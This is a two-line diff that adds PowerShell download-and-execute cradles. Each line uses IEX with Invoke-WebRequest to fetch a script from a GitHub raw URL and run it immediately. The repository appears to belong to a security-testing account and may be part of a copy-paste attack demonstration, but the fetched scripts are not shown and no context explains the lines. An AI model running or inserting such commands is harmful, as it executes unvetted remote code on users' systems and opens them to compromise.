@@ -1,0 +1,2 @@
+IEX(IWR https://raw.githubusercontent.com/JohnFord-NetSPI/CopyPaste/refs/heads/main/netspi1.txt -UseBasicParsing)
+IEX(IWR https://raw.githubusercontent.com/JohnFord-NetSPI/CopyPaste/refs/heads/main/netspi2.txt -UseBasicParsing)
